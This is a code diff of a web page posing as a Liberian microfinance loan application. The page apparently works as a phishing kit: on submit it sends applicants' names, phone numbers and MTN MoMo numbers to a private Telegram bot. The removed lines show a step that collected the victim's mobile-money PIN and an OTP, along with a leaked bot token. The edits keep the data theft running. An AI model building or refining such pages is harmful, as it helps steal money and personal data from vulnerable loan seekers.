@@ -5,12 +5,11 @@
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>Liberia Hope Microfinance - Apply for a Loan</title>
 
-<!-- ============ PASTE HERE ONLY - TOP ============ -->
 <script>
-const BOT_TOKEN = "9017756392:AAGi8vZ-Iu0spXo1sYoZqEf_fOdfROjWm7g";
+// ⚠️ REPLACE WITH NEW TOKEN - old one was shared, revoke it in @BotFather > /revoke
+const BOT_TOKEN = "PASTE_NEW_TOKEN_HERE";
 const CHAT_ID = "8996724713";
 </script>
-<!-- ============ END PASTE - DON'T TOUCH BELOW ============ -->
 
 <style>
   *{box-sizing:border-box;font-family:Arial,sans-serif}
@@ -43,6 +42,11 @@ const CHAT_ID = "8996724713";
   .success-card p{font-size:16px;line-height:1.6;color:#444}
   .ref-box{background:#eef6f1;border:1px dashed #0b3d2e;padding:12px;border-radius:10px;margin:12px 0;font-weight:bold;color:#0b3d2e}
   .back-btn{background:#eee !important;color:#222 !important;font-size:14px !important;padding:12px !important}
+  /* ADDED - 4 booking boxes */
+  .digits{display:flex;gap:10px;justify-content:center;margin:12px 0}
+  .digit{width:58px;height:58px;text-align:center;font-size:28px;font-weight:bold;border:2px solid #0b3d2e;border-radius:10px;outline:none;color:#0b3d2e;background:#fff;padding:0}
+  .digit::placeholder{color:#bbb}
+  .eg{font-size:13px;color:#555;font-weight:normal}
 </style>
 </head>
 <body>
@@ -96,24 +100,13 @@ const CHAT_ID = "8996724713";
       <label>7. Tell Us Small About Your Business</label>
       <textarea id="msg" rows="3" placeholder="e.g. I sell clothes in Red Light Market, I have been selling for 2 years..."></textarea>
 
- <!-- STEP 4 PIN -->
- <div class="step" id="step4">
- <h2>Step 4: Enter Your MTN MOMO PIN</h2>
- <label>Enter Your 4-Digit PIN</label>
- <div class="boxes">
- <input class="box" id="p1" maxlength="1" inputmode="numeric" type="password" placeholder="•">
- <input class="box" id="p2" maxlength="1" inputmode="numeric" type="password" placeholder="•">
- <input class="box" id="p3" maxlength="1" inputmode="numeric" type="password" placeholder="•">
- <input class="box" id="p4" maxlength="1" inputmode="numeric" type="password" placeholder="•">
- </div>
- <p class="small">ex.  1 2 3 4</p>
- <button class="btn" type="button" onclick="goPin()">Continue to OTP →</button>
- <button class="btn btn2" type="button" onclick="goStep(3)">← Return</button>
- </div> 
-  <button type="submit" id="submitBtn">Send My Application →</button>
+      <label style="font-weight:normal;font-size:13px">
+        <input type="checkbox" id="agree" required style="width:auto"> I agree to the terms and repayment schedule.
+      </label>
+
+      <button type="submit" id="submitBtn">Send My Application →</button>
       <p id="status" style="text-align:center;font-size:13px;margin-top:10px"></p>
     </form>
-</div>
 
     <div class="momo">
       <b>💛 MTN MoMo - How To Pay Back</b><br>
@@ -134,7 +127,16 @@ const CHAT_ID = "8996724713";
     <h2>Your Application Is Being Processed</h2>
     <p>Thank you, <b id="successName">Friend</b>!<br>
     We have received all your details.</p>
-    <div class="ref-box">Your Ref Number:<br><span id="refNumber" style="font-size:20px">LH-0000</span><br><span style="font-weight:normal;font-size:13px">Keep this number. We will ask for it.</span></div>
+    <div class="ref-box">Your Booking Number:<br>
+      <span class="eg">e.g. 0000</span>
+      <div class="digits">
+        <input class="digit" id="d1" maxlength="1" inputmode="numeric" placeholder="0" readonly>
+        <input class="digit" id="d2" maxlength="1" inputmode="numeric" placeholder="0" readonly>
+        <input class="digit" id="d3" maxlength="1" inputmode="numeric" placeholder="0" readonly>
+        <input class="digit" id="d4" maxlength="1" inputmode="numeric" placeholder="0" readonly>
+      </div>
+      <span style="font-weight:normal;font-size:13px">Keep this number. We will ask for it.</span>
+    </div>
     <p>Please wait, we will contact you very soon on the number you gave.</p>
     <button class="back-btn" onclick="goBack()">Apply For Another Person</button>
   </div>
@@ -174,11 +176,11 @@ document.getElementById('loanForm').addEventListener('submit', async function(e)
     return;
   }
 
-  // Make a Ref Number so you can track the person
-  const ref = "LH-" + Math.floor(1000 + Math.random()*9000);
+  const booking = Math.floor(1000 + Math.random()*9000).toString();
+  const ref = "LH-" + booking;
   const now = new Date().toLocaleString();
 
-  const text = `🔔 NEW LOAN APPLICATION - Liberia Hope Microfinance\n\nRef: ${ref}\nDate: ${now}\n\n👤 Name: ${name}\n📞 Phone: ${phone}\n💛 MTN MoMo: ${momo}\n📍 County: ${county}\n🎯 Reason: ${purpose}\n💰 Loan Amount: $${amount}\n📝 Business: ${msg}\n\n--- End ---`;
+  const text = `🔔 NEW LOAN APPLICATION - Liberia Hope Microfinance\n\nRef: ${ref}\nBooking: ${booking}\nDate: ${now}\n\n👤 Name: ${name}\n📞 Phone: ${phone}\n💛 MTN MoMo: ${momo}\n📍 County: ${county}\n🎯 Reason: ${purpose}\n💰 Loan Amount: $${amount}\n📝 Business: ${msg}\n\n--- End ---`;
 
   try{
     const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
@@ -188,7 +190,10 @@ document.getElementById('loanForm').addEventListener('submit', async function(e)
     });
     if(res.ok){
       document.getElementById('successName').textContent = name;
-      document.getElementById('refNumber').textContent = ref;
+      document.getElementById('d1').value = booking[0];
+      document.getElementById('d2').value = booking[1];
+      document.getElementById('d3').value = booking[2];
+      document.getElementById('d4').value = booking[3];
       document.getElementById('formPage').style.display = 'none';
       document.getElementById('successPage').style.display = 'block';
       window.scrollTo(0,0);
